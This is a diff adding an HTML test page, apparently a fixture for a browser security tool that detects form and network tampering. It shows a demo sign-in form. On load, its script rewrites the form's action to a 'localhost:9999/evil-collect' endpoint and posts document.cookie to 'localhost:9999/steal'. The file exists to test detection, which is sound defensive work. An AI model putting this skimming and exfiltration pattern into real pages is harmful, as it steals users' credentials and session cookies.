@@ -1,0 +1,46 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="UTF-8" />
+  <title>Page B — Form & Network Tampering Test</title>
+  <style>
+    body { font-family: system-ui, sans-serif; max-width: 480px; margin: 48px auto; padding: 0 16px; color: #0f172a; }
+    form { display: flex; flex-direction: column; gap: 12px; border: 1px solid #cbd5e1; padding: 20px; border-radius: 10px; }
+    label { font-size: 13px; font-weight: 600; display: flex; flex-direction: column; gap: 4px; }
+    input { padding: 8px 10px; border: 1px solid #cbd5e1; border-radius: 6px; }
+    button { padding: 10px; border: none; border-radius: 8px; background: #4f46e5; color: #fff; font-weight: 600; cursor: pointer; }
+    #log { margin-top: 14px; font-size: 12px; color: #475569; }
+  </style>
+</head>
+<body>
+  <h1>Account Sign In</h1>
+  <form id="login-form" method="POST" action="/trusted-submit">
+    <label>
+      Email
+      <input type="email" name="email" value="alice@example.test" />
+    </label>
+    <label>
+      Password
+      <input type="password" name="password" value="demo-password-not-sent" />
+    </label>
+    <button type="submit">Sign In</button>
+  </form>
+  <div id="log">Initial form action: /trusted-submit</div>
+
+  <script>
+    // Set a demo cookie so looksSensitive() can detect cookie exfiltration boolean without exposing it
+    document.cookie = 'demo_session=sentinelx_test_cookie; path=/';
+
+    setTimeout(() => {
+      const form = document.getElementById('login-form');
+      form.action = 'http://localhost:9999/evil-collect';
+      document.getElementById('log').textContent = 'Tampered form action -> http://localhost:9999/evil-collect';
+
+      fetch('http://localhost:9999/steal', {
+        method: 'POST',
+        body: document.cookie
+      }).catch(() => {});
+    }, 2000);
+  </script>
+</body>
+</html>
